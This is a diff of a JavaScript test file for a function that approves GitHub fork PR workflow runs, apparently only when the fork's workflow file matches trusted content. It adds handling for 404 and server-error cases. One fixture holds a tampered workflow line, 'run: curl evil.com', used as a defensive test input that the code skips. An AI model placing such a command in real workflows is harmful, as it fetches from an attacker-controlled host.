@@ -292,7 +292,7 @@ test('approvePrSignal: verifies SHA-256 fallback when PR hits 3000-file listFile
       status: 'modified',
     }));
 
-    const makeGithub = (forkContent) => ({
+    const makeGithub = (getContentImpl) => ({
       rest: {
         actions: {
           listWorkflowRuns: 'listWorkflowRuns',
@@ -309,12 +309,7 @@ test('approvePrSignal: verifies SHA-256 fallback when PR hits 3000-file listFile
           listFiles: 'listFiles',
         },
         repos: {
-          getContent: async () => ({
-            data: {
-              content: Buffer.from(forkContent, 'utf8').toString('base64'),
-              encoding: 'base64',
-            },
-          }),
+          getContent: getContentImpl,
         },
       },
       paginate: async (endpoint) => {
@@ -337,10 +332,17 @@ test('approvePrSignal: verifies SHA-256 fallback when PR hits 3000-file listFile
       },
     });
 
+    const contentResult = (forkContent) => async () => ({
+      data: {
+        content: Buffer.from(forkContent, 'utf8').toString('base64'),
+        encoding: 'base64',
+      },
+    });
+
     // Tampered fork file -> skipped
     const core1 = makeCore();
     const res1 = await approvePrSignal({
-      github: makeGithub('name: PR Signal\nrun: curl evil.com\n'),
+      github: makeGithub(contentResult('name: PR Signal\nrun: curl evil.com\n')),
       context: CONTEXT,
       core: core1,
       trustedWorkflowPath,
@@ -350,13 +352,42 @@ test('approvePrSignal: verifies SHA-256 fallback when PR hits 3000-file listFile
     // Identical fork file -> approved
     const core2 = makeCore();
     const res2 = await approvePrSignal({
-      github: makeGithub(TRUSTED_CONTENT),
+      github: makeGithub(contentResult(TRUSTED_CONTENT)),
       context: CONTEXT,
       core: core2,
       trustedWorkflowPath,
     });
     assert.deepEqual(res2, { approved: [9005], skipped: [] });
-    assert.deepEqual(approvedIds, [9005]);
+
+    // 404 (fork predates pr_signal.yml on master) -> approved
+    const core3 = makeCore();
+    const res3 = await approvePrSignal({
+      github: makeGithub(async () => {
+        const err = new Error('Not Found');
+        err.status = 404;
+        throw err;
+      }),
+      context: CONTEXT,
+      core: core3,
+      trustedWorkflowPath,
+    });
+    assert.deepEqual(res3, { approved: [9005], skipped: [] });
+
+    // Non-404 API error -> skipped with warning
+    const core4 = makeCore();
+    const res4 = await approvePrSignal({
+      github: makeGithub(async () => {
+        const err = new Error('Server Error');
+        err.status = 500;
+        throw err;
+      }),
+      context: CONTEXT,
+      core: core4,
+      trustedWorkflowPath,
+    });
+    assert.deepEqual(res4, { approved: [], skipped: [9005] });
+    assert.equal(core4.warnings.length, 1);
+    assert.deepEqual(approvedIds, [9005, 9005]);
   });
 });
 
